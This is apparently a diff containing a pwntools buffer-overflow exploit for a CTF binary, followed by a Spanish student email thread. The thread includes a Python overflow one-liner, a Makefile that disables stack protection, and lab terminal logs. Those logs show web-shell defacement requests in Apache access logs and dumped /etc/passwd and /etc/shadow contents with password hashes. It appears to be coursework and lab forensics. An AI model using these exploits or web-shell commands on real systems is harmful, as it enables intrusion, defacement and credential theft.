@@ -1,0 +1,422 @@
+
+
+from pwn import *
+
+# 1. Ejecutar el binario
+p = process('./barca_ctf')
+elf = ELF('./barca_ctf')
+
+# 2. Navegar el menú para Iniciar Sesión (Asegúrate de haber registrado al usuario 'admin'/'1234' antes a mano)
+p.recvuntil(b'Opcion: ')
+p.sendline(b'1')
+
+p.recvuntil(b'Usuario: ')
+p.sendline(b'admin')
+
+p.recvuntil(b'Contrasena: ')
+p.sendline(b'1234')
+
+# Pasar la pantalla de "Presiona ENTER para continuar"
+p.recvuntil(b'continuar...')
+p.sendline(b'')
+
+# 3. Entrar a la función vulnerable (Buscar jugador)
+p.recvuntil(b'Opcion: ')
+p.sendline(b'3')
+p.recvuntil(b'buscar: ')
+
+# 4. Construir el Payload
+# 40 bytes para desbordar el buffer de 32 y el RBP de 8
+padding = b'A' * 40 
+
+# Pwntools encuentra automáticamente la dirección de win() y la empaqueta al revés (Little Endian)
+direccion_win = p64(elf.symbols['win']) 
+
+payload = padding + direccion_win
+
+# 5. Enviar el ataque
+print("[+] Enviando Payload de Buffer Overflow...")
+p.sendline(payload)
+
+# 6. Recibir la salida (¡Aquí saldrá tu flag!)
+p.interactive()
+
+ 
+
+En nov 23, 2026 el 6:01 p. m., Skoczen Hamim, Karlos Omar (skoczen.161671) escribió:
+
+ 
+
+Opción: =======================================
+        SISTEMA DE GESTIÓN TUI         
+=======================================
+--- REGISTRO DE NUEVO USUARIO ---
+
+Introduzca el nuevo nombre de usuario:
+xjklxjnvx
+Introduzca la contraseña:
+[+] Usuario 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA�@' registrado con éxito.
+
+
+Segmentation fault (core dumped)
+ssi07@TLM46:~/Desktop/Trabajo Final P1$
+ssi07@TLM46:~/Desktop/Trabajo Final P1$
+ssi07@TLM46:~/Desktop/Trabajo Final P1$ (python3 -c 'import sys, struct; sys.stdout.buffer.write(b"1\n2\n" + b"A"*120 + struct.pack("<Q", 0x004012d6) + b"\n")'; cat) | ./gestion_app
+
+ 
+
+ 
+
+En nov 23, 2026 el 5:58 p. m., Mosquera Martínez, Pablo (mosquera.147157) escribió:
+
+ 
+
+(python3 -c 'import sys, struct; sys.stdout.buffer.write(b"1\n2\n" + b"A"*120 + struct.pack("<Q", 0x004012d6) + b"\n")'; cat) | ./gestion_app
+
+ 
+
+En nov 23, 2026 el 5:21 p. m., Skoczen Hamim, Karlos Omar (skoczen.161671) escribió:
+
+ 
+
+ssi07@TLM46:~/Desktop/Trabajo Final P1$ make
+Makefile:10: *** missing separator.  Stop.
+ssi07@TLM46:~/Desktop/Trabajo Final P1$ make
+gcc -Wall -m32 -fno-stack-protector -z execstack -no-pie -o gestion_app main.c
+In file included from main.c:1:
+/usr/include/stdio.h:27:10: fatal error: bits/libc-header-start.h: No such file or directory
+   27 | #include <bits/libc-header-start.h>
+      |          ^~~~~~~~~~~~~~~~~~~~~~~~~~
+compilation terminated.
+make: *** [Makefile:10: gestion_app] Error 1
+ssi07@TLM46:~/Desktop/Trabajo Final P1$
+
+ 
+
+ 
+
+En nov 23, 2026 el 5:16 p. m., Mosquera Martínez, Pablo (mosquera.147157) escribió:
+
+ 
+
+CC = gcc
+# Cambiar a -m32 si el binario original es de 64 bits, o -m64 si es de 32 bits.
+# -fno-stack-protector y -z execstack se utilizan comúnmente en entornos de laboratorio para permitir el desbordamiento.
+CFLAGS = -Wall -m64 -fno-stack-protector -z execstack -no-pie
+TARGET = gestion_app
+
+all: $(TARGET)
+
+$(TARGET): main.c
+    $(CC) $(CFLAGS) -o $(TARGET) main.c
+
+clean:
+    rm -f $(TARGET) *.dat
+
+ 
+
+En nov 16, 2026 el 6:24 p. m., Skoczen Hamim, Karlos Omar (skoczen.161671) escribió:
+
+ 
+
+user1@b077b0b9a46b:/$ last -i | head -10
+-bash: last: command not found
+user1@b077b0b9a46b:/$ sudo grep "Accepted" /var/log/auth.log | tail -n 15
+[sudo] password for user1:
+grep: /var/log/auth.log: No such file or directory
+user1@b077b0b9a46b:/$ tail -n 20 ~/.bash_history
+ls
+cd ..
+cd home
+ls
+cd user1/
+ls
+ls -a
+cd .ssh
+ls
+rm authorized_keys
+ls
+cat known_hosts
+cd
+cd ..
+cd /var/www/
+ls
+cd html/
+vi index.html
+passwd
+exit
+user1@b077b0b9a46b:/$ sudo tail -n 20 /root/.bash_history
+exit
+apt install nano
+ping -c 4 8.8.8.8
+exit
+campnou
+sudo apt install nano
+exit
+campnou
+cd .configure
+ls -a
+cd root/
+ls -a
+cd .configure
+ls
+ls -a
+cd ..
+cat root.txt
+exit
+user1@b077b0b9a46b:/$ sudo tail -n 30 /var/log/apache2/access.log
+10.42.1.2 - - [07/Sep/2026:15:52:20 +0000] "GET / HTTP/1.1" 200 765 "-" "curl/8.14.1"
+10.42.1.1 - - [14/Sep/2026:10:27:43 +0000] "GET /img/backdoor.php?password=ssihackme2024&cmd=echo+\"<h1>Page+has+been+Hacked</h1>\">>/var/www/html/index.html HTTP/1.1" 200 147 "-" "curl/8.14.1"
+10.42.1.1 - - [14/Sep/2026:10:27:43 +0000] "GET /styles.php?password=ssihackme2024&cmd=echo+\"<h1>Page+has+been+Hacked</h1>\">>/var/www/html/index.html HTTP/1.1" 200 147 "-" "curl/8.14.1"
+10.42.1.1 - - [14/Sep/2026:10:27:47 +0000] "GET / HTTP/1.1" 200 846 "-" "curl/8.14.1"
+10.42.1.1 - - [14/Sep/2026:10:31:17 +0000] "GET / HTTP/1.1" 200 846 "-" "curl/8.14.1"
+10.42.1.1 - - [14/Sep/2026:10:34:04 +0000] "GET / HTTP/1.1" 200 846 "-" "curl/8.14.1"
+10.42.1.1 - - [14/Sep/2026:10:35:06 +0000] "GET / HTTP/1.1" 200 846 "-" "curl/8.14.1"
+10.42.1.1 - - [14/Sep/2026:10:47:42 +0000] "GET / HTTP/1.1" 200 846 "-" "curl/8.14.1"
+10.42.1.1 - - [14/Sep/2026:10:53:48 +0000] "GET / HTTP/1.1" 200 846 "-" "curl/8.14.1"
+10.42.1.1 - - [14/Sep/2026:10:56:14 +0000] "GET / HTTP/1.1" 200 846 "-" "curl/8.14.1"
+10.42.1.1 - - [14/Sep/2026:11:08:49 +0000] "GET / HTTP/1.1" 200 846 "-" "curl/8.14.1"
+10.42.1.1 - - [14/Sep/2026:12:59:53 +0000] "GET / HTTP/1.1" 200 846 "-" "curl/8.14.1"
+10.42.1.1 - - [07/Oct/2026:16:01:58 +0000] "GET /img/backdoor.php?password=ssihackme2024&cmd=echo+\"<h1>Page+has+been+Hacked</h1>\">>/var/www/html/index.html HTTP/1.1" 200 147 "-" "curl/8.14.1"
+10.42.1.1 - - [07/Oct/2026:16:01:58 +0000] "GET /styles.php?password=ssihackme2024&cmd=echo+\"<h1>Page+has+been+Hacked</h1>\">>/var/www/html/index.html HTTP/1.1" 200 147 "-" "curl/8.14.1"
+10.42.1.1 - - [07/Oct/2026:16:01:59 +0000] "GET / HTTP/1.1" 200 816 "-" "curl/8.14.1"
+10.42.1.1 - - [07/Oct/2026:16:19:21 +0000] "GET / HTTP/1.1" 200 816 "-" "curl/8.14.1"
+10.42.1.1 - - [19/Oct/2026:07:48:38 +0000] "GET /img/backdoor.php?password=ssihackme2024&cmd=echo+\"<h1>Page+has+been+Hacked</h1>\">>/var/www/html/index.html HTTP/1.1" 200 147 "-" "curl/8.14.1"
+10.42.1.1 - - [19/Oct/2026:07:48:38 +0000] "GET /styles.php?password=ssihackme2024&cmd=echo+\"<h1>Page+has+been+Hacked</h1>\">>/var/www/html/index.html HTTP/1.1" 200 147 "-" "curl/8.14.1"
+10.42.1.1 - - [19/Oct/2026:07:48:39 +0000] "GET / HTTP/1.1" 200 876 "-" "curl/8.14.1"
+10.42.1.1 - - [19/Oct/2026:08:02:17 +0000] "GET / HTTP/1.1" 200 876 "-" "curl/8.14.1"
+10.42.1.1 - - [19/Oct/2026:08:02:31 +0000] "GET / HTTP/1.1" 200 876 "-" "curl/8.14.1"
+10.42.1.1 - - [16/Nov/2026:15:48:42 +0000] "GET /img/backdoor.php?password=ssihackme2024&cmd=echo+\"<h1>Page+has+been+Hacked</h1>\">>/var/www/html/index.html HTTP/1.1" 200 147 "-" "curl/8.14.1"
+10.42.1.1 - - [16/Nov/2026:15:48:42 +0000] "GET /styles.php?password=ssihackme2024&cmd=echo+\"<h1>Page+has+been+Hacked</h1>\">>/var/www/html/index.html HTTP/1.1" 200 147 "-" "curl/8.14.1"
+10.42.1.1 - - [16/Nov/2026:15:48:43 +0000] "GET / HTTP/1.1" 200 936 "-" "curl/8.14.1"
+10.42.1.1 - - [16/Nov/2026:16:51:36 +0000] "GET /img/backdoor.php?password=ssihackme2024&cmd=echo+\"<h1>Page+has+been+Hacked</h1>\">>/var/www/html/index.html HTTP/1.1" 200 147 "-" "curl/8.14.1"
+10.42.1.1 - - [16/Nov/2026:16:51:36 +0000] "GET /styles.php?password=ssihackme2024&cmd=echo+\"<h1>Page+has+been+Hacked</h1>\">>/var/www/html/index.html HTTP/1.1" 200 147 "-" "curl/8.14.1"
+10.42.1.1 - - [16/Nov/2026:16:51:38 +0000] "GET / HTTP/1.1" 200 816 "-" "curl/8.14.1"
+10.42.1.1 - - [16/Nov/2026:17:17:37 +0000] "GET /img/backdoor.php?password=ssihackme2024&cmd=echo+\"<h1>Page+has+been+Hacked</h1>\">>/var/www/html/index.html HTTP/1.1" 200 147 "-" "curl/8.14.1"
+10.42.1.1 - - [16/Nov/2026:17:17:37 +0000] "GET /styles.php?password=ssihackme2024&cmd=echo+\"<h1>Page+has+been+Hacked</h1>\">>/var/www/html/index.html HTTP/1.1" 200 147 "-" "curl/8.14.1"
+10.42.1.1 - - [16/Nov/2026:17:17:38 +0000] "GET / HTTP/1.1" 200 816 "-" "curl/8.14.1"
+user1@b077b0b9a46b:/$
+
+ 
+
+ 
+
+En nov 16, 2026 el 5:35 p. m., Mosquera Martínez, Pablo (mosquera.147157) escribió:
+
+ 
+
+ssh-copy-id -p 42001 user1@10.6.31.7
+
+ 
+
+En nov 16, 2026 el 5:15 p. m., Skoczen Hamim, Karlos Omar (skoczen.161671) escribió:
+
+ 
+
+user1@b077b0b9a46b:~$ ps aux
+USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND
+root           1  0.0  0.0   4064  1664 ?        Ss   Sep02   2:05 /bin/bash /op
+root          64  0.0  0.0  11744  3972 ?        Ss   Sep02   0:00 sshd: /usr/sb
+root          81  0.0  0.0 237952   264 ?        Ss   Sep02   2:45 /usr/sbin/apa
+www-data      84  0.0  0.0 238484  7012 ?        S    Sep02   0:00 /usr/sbin/apa
+www-data      85  0.0  0.0 238484  6672 ?        S    Sep02   0:00 /usr/sbin/apa
+www-data      86  0.0  0.0 238484  2848 ?        S    Sep02   0:00 /usr/sbin/apa
+www-data      87  0.0  0.0 238484  1156 ?        S    Sep02   0:00 /usr/sbin/apa
+www-data      88  0.0  0.0 238484  1156 ?        S    Sep02   0:00 /usr/sbin/apa
+root         100  0.0  0.0   3844   984 ?        Ss   Sep02   0:23 /usr/sbin/cro
+root      976080  0.0  0.0  19888 12888 ?        Ss   16:01   0:00 sshd-session:
+user1     976087  0.1  0.0  19996  7340 ?        S    16:01   0:00 sshd-session:
+user1     976088  0.0  0.0   4844  4420 pts/0    Ss   16:01   0:00 -bash
+root      976237  0.0  0.0   2588  1712 ?        S    16:07   0:00 sleep 20
+user1     976238  0.0  0.0   6400  3872 pts/0    R+   16:07   0:00 ps aux
+user1@b077b0b9a46b:~$ ps
+    PID TTY          TIME CMD
+ 976088 pts/0    00:00:00 bash
+ 976241 pts/0    00:00:00 ps
+user1@b077b0b9a46b:~$ cd usr
+-bash: cd: usr: No such file or directory
+user1@b077b0b9a46b:~$ ls
+home  user.txt
+user1@b077b0b9a46b:~$ cd
+user1@b077b0b9a46b:~$ cd ..
+user1@b077b0b9a46b:/home$ cd ..
+user1@b077b0b9a46b:/$ cd usr/
+user1@b077b0b9a46b:/usr$ cd sbin
+user1@b077b0b9a46b:/usr/sbin$ cat cro
+cat: cro: No such file or directory
+user1@b077b0b9a46b:/usr/sbin$ ls
+a2disconf  agetty         chcpu           dmstats            exim_dumpdb     exiqsumm      groupdel     installkernel  mii-tool              pam_timestamp_check  pwhistory_helper  rsmtp         split-logfile      sysctl                      update-rc.d    zramctl
+a2dismod   apache2        check_forensic  dpkg-preconfigure  exim_fixdb      exiwhat       groupmod     invoke-rc.d    mkfs                  phpdismod            pwunconv          rtcwake       sshd               syslog2eximlog              update-shells
+a2dissite  apache2ctl     chgpasswd       dpkg-reconfigure   exim_id_update  faillock      grpck        ipmaddr        mkhomedir_helper      phpenmod             rarp              runlevel      start-stop-daemon  tarcat                      useradd
+a2enconf   apachectl      chmem           exicyclog          exim_lock       findfs        grpconv      iptunnel       mkswap                phpquery             readprofile       runq          sudo_logsrvd       telinit                     userdel
+a2enmod    arp            chpasswd        exigrep            exim_msgdate    fsck          grpunconv    isosize        nameif                pivot_root           reboot            runuser       sudo_sendlog       unix_chkpwd                 usermod
+a2ensite   blkdeactivate  chroot          exim               exim_tidydb     fsfreeze      halt         killall5       newusers              plipconfig           remove-shell      sendmail      sulogin            unix_update                 vigr
+a2query    blkdiscard     cron            exim4              eximstats       fstab-decode  httxt2dbm    ldattach       nologin               policy-rc.d          rmail             service       swaplabel          update-ca-certificates      vipw
+add-shell  blkid          delgroup        exim_checkaccess   exinext         fstrim        iconvconfig  ldconfig       pam-auth-update       poweroff             rmt               shadowconfig  swapoff            update-exim4.conf           visudo
+addgroup   blkzone        deluser         exim_convert4r4    exipick         getty         ifconfig     losetup        pam_getenv            pwck                 rmt-tar           shutdown      swapon             update-exim4.conf.template  wipefs
+adduser    blockdev       dmsetup         exim_dbmbuild      exiqgrep        groupadd      init         make-ssl-cert  pam_namespace_helper  pwconv               route             slattach      switch_root        update-passwd               zic
+user1@b077b0b9a46b:/usr/sbin$ sudo netstat -tulpn
+Active Internet connections (only servers)
+Proto Recv-Q Send-Q Local Address           Foreign Address         State       PID/Program name    
+tcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN      81/apache2          
+tcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN      64/sshd: /usr/sbin/
+tcp        0      0 127.0.0.11:43125        0.0.0.0:*               LISTEN      -                   
+tcp6       0      0 :::22                   :::*                    LISTEN      64/sshd: /usr/sbin/
+udp        0      0 127.0.0.11:45633        0.0.0.0:*                           -                   
+user1@b077b0b9a46b:/usr/sbin$ ipconfig
+-bash: ipconfig: command not found
+user1@b077b0b9a46b:/usr/sbin$ ifconfig
+-bash: ifconfig: command not found
+user1@b077b0b9a46b:/usr/sbin$ sudo ifconfig
+eth0: flags=4163<UP,BROADCAST,RUNNING,MULTICAST>  mtu 1500
+        inet 10.42.1.100  netmask 255.255.0.0  broadcast 10.42.255.255
+        ether fa:c5:5b:80:40:d3  txqueuelen 0  (Ethernet)
+        RX packets 121042  bytes 12353811 (11.7 MiB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 118761  bytes 12771870 (12.1 MiB)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+
+lo: flags=73<UP,LOOPBACK,RUNNING>  mtu 65536
+        inet 127.0.0.1  netmask 255.0.0.0
+        inet6 ::1  prefixlen 128  scopeid 0x10<host>
+        loop  txqueuelen 1000  (Local Loopback)
+        RX packets 67861  bytes 4886026 (4.6 MiB)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 67861  bytes 4886026 (4.6 MiB)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+
+user1@b077b0b9a46b:/usr/sbin$ ps -ef
+UID          PID    PPID  C STIME TTY          TIME CMD
+root           1       0  0 Sep02 ?        00:02:05 /bin/bash /opt/src/execute.sh
+root          64       1  0 Sep02 ?        00:00:00 sshd: /usr/sbin/sshd [listener] 0 of 10-100 startups
+root          81       1  0 Sep02 ?        00:02:45 /usr/sbin/apache2 -k start
+www-data      84      81  0 Sep02 ?        00:00:00 /usr/sbin/apache2 -k start
+www-data      85      81  0 Sep02 ?        00:00:00 /usr/sbin/apache2 -k start
+www-data      86      81  0 Sep02 ?        00:00:00 /usr/sbin/apache2 -k start
+www-data      87      81  0 Sep02 ?        00:00:00 /usr/sbin/apache2 -k start
+www-data      88      81  0 Sep02 ?        00:00:00 /usr/sbin/apache2 -k start
+root         100       1  0 Sep02 ?        00:00:23 /usr/sbin/cron
+root      976080      64  0 16:01 ?        00:00:00 sshd-session: user1 [priv]
+user1     976087  976080  0 16:01 ?        00:00:00 sshd-session: user1@pts/0
+user1     976088  976087  0 16:01 pts/0    00:00:00 -bash
+root      976318       1  0 16:11 ?        00:00:00 sleep 20
+user1     976319  976088  0 16:11 pts/0    00:00:00 ps -ef
+user1@b077b0b9a46b:/usr/sbin$ cd ..
+user1@b077b0b9a46b:/usr$ cd ..
+user1@b077b0b9a46b:/$ sudo crontab -l
+no crontab for root
+user1@b077b0b9a46b:/$ crontab -l
+no crontab for user1
+user1@b077b0b9a46b:/$ cd usr/sbin/cron
+-bash: cd: usr/sbin/cron: Not a directory
+user1@b077b0b9a46b:/$ cd etc
+user1@b077b0b9a46b:/etc$ ls
+X11           bindresvport.blacklist  cron.daily    debconf.conf     environment  gshadow      hosts.deny   ld.so.conf.d   mail.rc         networks       passwd-    rc0.d  rcS.d        services  subgid             sudoers.d   ucf.conf
+adduser.conf  binfmt.d                cron.hourly   debian_version   ethertypes   gshadow-     init.d       ldap           mailname        nsswitch.conf  perl       rc1.d  resolv.conf  shadow    subgid-            supercat    ufw
+aliases       ca-certificates         cron.monthly  default          exim4        gss          issue        libaudit.conf  mime.types      opt            php        rc2.d  rmt          shadow-   subuid             sv          update-motd.d
+alternatives  ca-certificates.conf    cron.weekly   deluser.conf     fstab        host.conf    issue.net    localtime      modules-load.d  os-release     ppp        rc3.d  rpc          shells    subuid-            sysctl.d    vconsole.conf
+apache2       credstore               cron.yearly   dhcp             gai.conf     hostname     kernel       login.defs     motd            pam.conf       profile    rc4.d  runit        skel      sudo.conf          systemd     xattr.conf
+apt           credstore.encrypted     crontab       dpkg             group        hosts        ld.so.cache  logrotate.d    mtab            pam.d          profile.d  rc5.d  security     ssh       sudo_logsrvd.conf  terminfo    xdg
+bash.bashrc   cron.d                  dbus-1        email-addresses  group-       hosts.allow  ld.so.conf   machine-id     netconfig       passwd         protocols  rc6.d  selinux      ssl       sudoers            tmpfiles.d
+user1@b077b0b9a46b:/etc$ cd cr
+credstore/           credstore.encrypted/ cron.d/              cron.daily/          cron.hourly/         cron.monthly/        cron.weekly/         cron.yearly/         crontab              
+user1@b077b0b9a46b:/etc$ cd cr
+credstore/           credstore.encrypted/ cron.d/              cron.daily/          cron.hourly/         cron.monthly/        cron.weekly/         cron.yearly/         crontab              
+user1@b077b0b9a46b:/etc$ cat cron
+cat: cron: No such file or directory
+user1@b077b0b9a46b:/etc$ cat cron
+cron.d/       cron.daily/   cron.hourly/  cron.monthly/ cron.weekly/  cron.yearly/  crontab       
+user1@b077b0b9a46b:/etc$ cat cron
+cron.d/       cron.daily/   cron.hourly/  cron.monthly/ cron.weekly/  cron.yearly/  crontab       
+user1@b077b0b9a46b:/etc$ cat crontab
+# /etc/crontab: system-wide crontab
+# Unlike any other crontab you don't have to run the `crontab'
+# command to install the new version when you edit this file
+# and files in /etc/cron.d. These files also have username fields,
+# that none of the other crontabs do.
+
+SHELL=/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
+
+# Example of job definition:
+# .---------------- minute (0 - 59)
+# |  .------------- hour (0 - 23)
+# |  |  .---------- day of month (1 - 31)
+# |  |  |  .------- month (1 - 12) OR jan,feb,mar,apr ...
+# |  |  |  |  .---- day of week (0 - 6) (Sunday=0 or 7) OR sun,mon,tue,wed,thu,fri,sat
+# |  |  |  |  |
+# *  *  *  *  * user-name command to be executed
+17 *    * * *    root    cd / && run-parts --report /etc/cron.hourly
+25 6    * * *    root    test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.daily; }
+47 6    * * 7    root    test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.weekly; }
+52 6    1 * *    root    test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.monthly; }
+#
+user1@b077b0b9a46b:/etc$ cd passwd
+-bash: cd: passwd: Not a directory
+user1@b077b0b9a46b:/etc$ cat passwd
+root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
+_apt:x:42:65534::/nonexistent:/usr/sbin/nologin
+nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+systemd-network:x:998:998:systemd Network Management:/:/usr/sbin/nologin
+systemd-timesync:x:996:996:systemd Time Synchronization:/:/usr/sbin/nologin
+Debian-exim:x:100:101::/var/spool/exim4:/usr/sbin/nologin
+messagebus:x:995:995:System Message Bus:/nonexistent:/usr/sbin/nologin
+sshd:x:994:65534:sshd user:/run/sshd:/usr/sbin/nologin
+user1:x:1000:1000:,,,:/home/user1:/bin/bash
+admin2:x:1001:1001:,,,:/home/admin2:/bin/bash
+user1@b077b0b9a46b:/etc$ cd shadow
+-bash: cd: shadow: Not a directory
+user1@b077b0b9a46b:/etc$ ls -a
+.             apache2                 credstore            cron.yearly     dhcp             gai.conf   hostname     kernel         login.defs      motd           pam.conf  profile    rc4.d        runit     skel     sudo.conf          systemd        xattr.conf
+..            apt                     credstore.encrypted  crontab         dpkg             group      hosts        ld.so.cache    logrotate.d     mtab           pam.d     profile.d  rc5.d        security  ssh      sudo_logsrvd.conf  terminfo       xdg
+.pwd.lock     bash.bashrc             cron.d               dbus-1          email-addresses  group-     hosts.allow  ld.so.conf     machine-id      netconfig      passwd    protocols  rc6.d        selinux   ssl      sudoers            tmpfiles.d
+X11           bindresvport.blacklist  cron.daily           debconf.conf    environment      gshadow    hosts.deny   ld.so.conf.d   mail.rc         networks       passwd-   rc0.d      rcS.d        services  subgid   sudoers.d          ucf.conf
+adduser.conf  binfmt.d                cron.hourly          debian_version  ethertypes       gshadow-   init.d       ldap           mailname        nsswitch.conf  perl      rc1.d      resolv.conf  shadow    subgid-  supercat           ufw
+aliases       ca-certificates         cron.monthly         default         exim4            gss        issue        libaudit.conf  mime.types      opt            php       rc2.d      rmt          shadow-   subuid   sv                 update-motd.d
+alternatives  ca-certificates.conf    cron.weekly          deluser.conf    fstab            host.conf  issue.net    localtime      modules-load.d  os-release     ppp       rc3.d      rpc          shells    subuid-  sysctl.d           vconsole.conf
+user1@b077b0b9a46b:/etc$ cxat shadow
+-bash: cxat: command not found
+user1@b077b0b9a46b:/etc$ cat shadow
+cat: shadow: Permission denied
+user1@b077b0b9a46b:/etc$ sudo cat shadow
+root:$y$j9T$Zh9YIm7Eoig5WWXXw68hc0$/6nQriP9jfq3DT4Fo0Ad/dc8gfdHghI73tmk7ozdb77:20698:0:99999:7:::
+daemon:*:20689:0:99999:7:::
+bin:*:20689:0:99999:7:::
+sys:*:20689:0:99999:7:::
+sync:*:20689:0:99999:7:::
+games:*:20689:0:99999:7:::
+man:*:20689:0:99999:7:::
+lp:*:20689:0:99999:7:::
+mail:*:20689:0:99999:7:::
+news:*:20689:0:99999:7:::
+uucp:*:20689:0:99999:7:::
+proxy:*:20689:0:99999:7:::
+www-data:*:20689:0:99999:7:::
+backup:*:20689:0:99999:7:::
+list:*:20689:0:99999:7:::
+irc:*:20689:0:99999:7:::
+_apt:*:20689:0:99999:7:::
+nobody:*:20689:0:99999:7:::
+systemd-network:!*:20698:::::1:
+systemd-timesync:!*:20698:::::1:
+Debian-exim:!:20698::::::
+messagebus:!*:20698::::::
+sshd:!*:20698::::::
+user1:$y$j9T$ZxDt.khFpoycVr3opJykD/$r5UicddFV1AvCSwDnMCvcjVBYantOiUzVSTECjZwJOA:20717:0:99999:7:::
+admin2:$y$j9T$SlL4fAgESqpVc/yyl0.ld/$EAMIhP.N1yga00VJ55aozY3AkAXvQKUxyXlydU7jGD.:20698:0:99999:7:::
+user1@b077b0b9a46b:/etc$
